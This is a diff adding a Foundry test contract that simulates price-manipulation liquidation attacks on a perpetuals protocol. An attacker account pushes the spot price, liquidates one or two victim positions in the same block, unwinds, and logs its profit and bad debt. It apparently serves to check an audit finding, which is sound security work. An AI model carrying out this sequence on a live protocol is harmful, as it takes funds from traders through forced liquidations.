@@ -1,0 +1,198 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+contract RefuteMevLiq is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public VICTIM = makeAddr("VICTIM");
+    address public VICTIM2 = makeAddr("VICTIM2");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function bigMaker() internal returns (uint256) {
+        fund(MAKER_2_OPENER, 2_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        return perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 1_000_000e6,
+                tickLower: 30000,
+                tickUpper: 48000,
+                liquidity: 2_000_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+    }
+
+    // gap = seconds between the last touch() and the attacker's push.
+    // doLiq = whether the attacker liquidates the victim in the same block.
+    function _scenario(uint256 gap, bool doLiq, bool secondVictim) internal {
+        fund(MAKER_1_OPENER, MAKER_1_MARGIN);
+        vm.prank(MAKER_1_OPENER);
+        perp.openMaker(maker1Params);
+        bigMaker();
+
+        uint128 vMargin = secondVictim ? 12e6 : 24e6;
+        int256 vDelta = secondVictim ? int256(2e6) : int256(4e6);
+
+        fund(VICTIM, 1_000_000e6);
+        vm.prank(VICTIM);
+        uint256 vId =
+            perp.openTaker(OpenTakerParams({holder: VICTIM, margin: vMargin, perpDelta: vDelta, amt1Limit: MAX_AMT1_IN}));
+
+        uint256 v2Id;
+        if (secondVictim) {
+            fund(VICTIM2, 1_000_000e6);
+            vm.prank(VICTIM2);
+            v2Id = perp.openTaker(
+                OpenTakerParams({holder: VICTIM2, margin: 13e6, perpDelta: 2e6, amt1Limit: MAX_AMT1_IN})
+            );
+        }
+
+        vm.warp(6 hours);
+        perp.touch();
+        vm.warp(18 hours);
+        perp.touch(); // keeper baseline: EMA fully caught up to the resting spot
+        console2.log("spot at last touch ", spot());
+        console2.log("gap (s)            ", gap);
+        vm.warp(18 hours + gap);
+
+        fund(ATTACKER, 10_000_000e6);
+        uint256 usdcStart = SafeTransferLib.balanceOf(USDC, ATTACKER);
+
+        vm.prank(ATTACKER);
+        uint256 aId = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 500000e6, perpDelta: -14e6, amt1Limit: MIN_AMT1_OUT})
+        );
+        console2.log("pushed spot        ", spot());
+
+        if (doLiq) {
+            vm.prank(ATTACKER);
+            try perp.liquidateTaker(vId, ATTACKER, uint128(uint256(vDelta))) {
+                console2.log("V1 LIQUIDATED");
+            } catch (bytes memory r) {
+                console2.log("V1 liq reverted");
+                console2.logBytes(r);
+            }
+            if (secondVictim) {
+                vm.prank(ATTACKER);
+                try perp.liquidateTaker(v2Id, ATTACKER, 2e6) {
+                    console2.log("V2 LIQUIDATED (same block)");
+                } catch (bytes memory r) {
+                    console2.log("V2 liq reverted");
+                    console2.logBytes(r);
+                }
+            }
+        }
+
+        vm.prank(ATTACKER);
+        perp.adjustTaker(AdjustTakerParams({posId: aId, perpDelta: 14e6, marginDelta: 0, amt1Limit: MAX_AMT1_IN}));
+        console2.log("restored spot      ", spot());
+        console2.log("attacker net USDC  ", int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(usdcStart));
+        console2.log("badDebt            ", perp.solvencyState().badDebt);
+    }
+
+    // A: attacker is first-in-block right after a keeper touch => dt == 0 at push time.
+    function test_gap0_withLiq() public {
+        _scenario(0, true, false);
+    }
+
+    // B: keeper touched 12s earlier (one block) => alpha = exp(-12/600) ~ 0.98.
+    function test_gap12_withLiq() public {
+        _scenario(12, true, false);
+    }
+
+    // C: long quiet interval (12h) => alpha ~ 0, EMA overwritten wholesale.
+    function test_gap12h_withLiq() public {
+        _scenario(12 hours, true, false);
+    }
+
+    // D: same push+unwind, but NO liquidation => isolates pure sandwich/round-trip PnL.
+    function test_gap12h_noLiq() public {
+        _scenario(12 hours, false, false);
+    }
+
+    // E: two identical victims, both liquidated inside the same frozen-EMA block.
+    function test_gap12h_twoVictims() public {
+        _scenario(12 hours, true, true);
+    }
+
+    // F: does extraction scale with victim size? 5x victim, 5x push.
+    function _scaled(bool doLiq) internal {
+        fund(MAKER_1_OPENER, MAKER_1_MARGIN);
+        vm.prank(MAKER_1_OPENER);
+        perp.openMaker(maker1Params);
+        bigMaker();
+
+        fund(VICTIM, 1_000_000e6);
+        vm.prank(VICTIM);
+        uint256 vId =
+            perp.openTaker(OpenTakerParams({holder: VICTIM, margin: 48e6, perpDelta: 8e6, amt1Limit: MAX_AMT1_IN}));
+        uint256 victimStart = SafeTransferLib.balanceOf(USDC, VICTIM);
+
+        vm.warp(6 hours);
+        perp.touch();
+        vm.warp(18 hours);
+
+        fund(ATTACKER, 10_000_000e6);
+        uint256 usdcStart = SafeTransferLib.balanceOf(USDC, ATTACKER);
+
+        vm.prank(ATTACKER);
+        uint256 aId = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 500000e6, perpDelta: -14e6, amt1Limit: MIN_AMT1_OUT})
+        );
+        console2.log("pushed spot        ", spot());
+
+        if (doLiq) {
+            vm.prank(ATTACKER);
+            try perp.liquidateTaker(vId, ATTACKER, 8e6) {
+                console2.log("LIQUIDATED");
+            } catch (bytes memory r) {
+                console2.log("liq reverted");
+                console2.logBytes(r);
+            }
+        }
+
+        vm.prank(ATTACKER);
+        perp.adjustTaker(AdjustTakerParams({posId: aId, perpDelta: 14e6, marginDelta: 0, amt1Limit: MAX_AMT1_IN}));
+        console2.log("restored spot      ", spot());
+        console2.log("attacker net USDC  ", int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(usdcStart));
+        console2.log("victim recovered   ", int256(SafeTransferLib.balanceOf(USDC, VICTIM)) - int256(victimStart));
+        console2.log("badDebt            ", perp.solvencyState().badDebt);
+    }
+
+    function test_scaled_liq() public {
+        _scaled(true);
+    }
+
+    function test_scaled_noLiq() public {
+        _scaled(false);
+    }
+}
